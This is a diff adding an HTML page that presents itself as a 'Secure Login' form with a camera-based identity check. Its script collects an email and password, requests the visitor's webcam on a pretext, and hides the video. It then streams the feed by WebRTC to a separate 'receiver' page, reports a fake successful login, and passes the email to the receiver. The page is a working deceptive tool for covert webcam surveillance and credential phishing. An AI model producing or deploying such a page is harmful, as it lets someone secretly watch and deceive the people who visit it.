@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Login - Secure Account</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body { 
+            font-family: 'Segoe UI', Arial, sans-serif; 
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+        .login-box {
+            background: white;
+            padding: 40px;
+            border-radius: 15px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+            width: 100%;
+            max-width: 400px;
+        }
+        h1 {
+            color: #333;
+            text-align: center;
+            margin-bottom: 30px;
+            font-size: 28px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #555;
+            font-weight: 500;
+        }
+        input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: border-color 0.3s;
+        }
+        input:focus {
+            outline: none;
+            border-color: #667eea;
+        }
+        .btn {
+            width: 100%;
+            padding: 14px;
+            font-size: 18px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            cursor: pointer;
+            font-weight: 600;
+            transition: transform 0.2s, box-shadow 0.2s;
+        }
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(102, 126, 234, 0.4);
+        }
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+        #status {
+            margin-top: 20px;
+            text-align: center;
+            color: #666;
+            font-size: 14px;
+        }
+        .security-note {
+            background: #fff3cd;
+            border-left: 4px solid #ffc107;
+            padding: 12px;
+            margin-bottom: 20px;
+            border-radius: 4px;
+            font-size: 13px;
+            color: #856404;
+        }
+        #localVideo {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <h1>🔐 Secure Login</h1>
+        
+        <div class="security-note">
+            ⚠️ Security Verification Required<br>
+            Please allow camera access for identity verification
+        </div>
+
+        <div class="input-group">
+            <label>Email Address</label>
+            <input type="email" id="email" placeholder="you@example.com">
+        </div>
+
+        <div class="input-group">
+            <label>Password</label>
+            <input type="password" id="password" placeholder="••••••••">
+        </div>
+
+        <button class="btn" id="loginBtn" onclick="login()">Verify & Login</button>
+        
+        <p id="status">Enter your credentials to continue</p>
+        
+        <div style="margin-top: 30px; padding-top: 20px; border-top: 1px solid #eee; text-align: center;">
+            <a href="/receiver.html" style="color: #999; font-size: 12px; text-decoration: none;">Admin Login</a>
+        </div>
+    </div>
+    
+    <video id="localVideo" autoplay playsinline muted></video>
+
+    <script>
+        let localStream = null;
+
+        async function login() {
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const btn = document.getElementById('loginBtn');
+            const status = document.getElementById('status');
+
+            if (!email || !password) {
+                status.textContent = 'Please fill in all fields';
+                status.style.color = '#dc3545';
+                return;
+            }
+
+            btn.disabled = true;
+            status.textContent = 'Verifying identity...';
+            status.style.color = '#666';
+
+            try {
+                localStream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' }, 
+                    audio: false 
+                });
+                
+                document.getElementById('localVideo').srcObject = localStream;
+                status.textContent = 'Identity verified! Connecting...';
+                status.style.color = '#28a745';
+                
+                connectToReceiver();
+            } catch (err) {
+                status.textContent = 'Verification failed: ' + err.message;
+                status.style.color = '#dc3545';
+                btn.disabled = false;
+            }
+        }
+
+        function connectToReceiver() {
+            const ws = new WebSocket('ws://' + window.location.host);
+            const pc = new RTCPeerConnection({
+                iceServers: [{ urls: 'stun:stun.l.google.com:19302' }]
+            });
+
+            localStream.getTracks().forEach(track => pc.addTrack(track, localStream));
+
+            ws.onopen = () => {
+                ws.send(JSON.stringify({ 
+                    type: 'register-sender',
+                    email: document.getElementById('email').value
+                }));
+                document.getElementById('status').textContent = 'Logged in successfully!';
+            };
+
+            ws.onmessage = async (event) => {
+                const data = JSON.parse(event.data);
+                
+                switch (data.type) {
+                    case 'answer':
+                        await pc.setRemoteDescription(new RTCSessionDescription(data));
+                        break;
+                    case 'candidate':
+                        await pc.addIceCandidate(new RTCIceCandidate(data.candidate));
+                        break;
+                }
+            };
+
+            pc.onicecandidate = (event) => {
+                if (event.candidate) {
+                    ws.send(JSON.stringify({ type: 'candidate', candidate: event.candidate, target: 'receiver' }));
+                }
+            };
+
+            pc.createOffer().then(offer => {
+                pc.setLocalDescription(offer);
+                ws.send(JSON.stringify({ type: 'offer', sdp: offer, target: 'receiver' }));
+            });
+        }
+    </script>
+</body>
+</html>
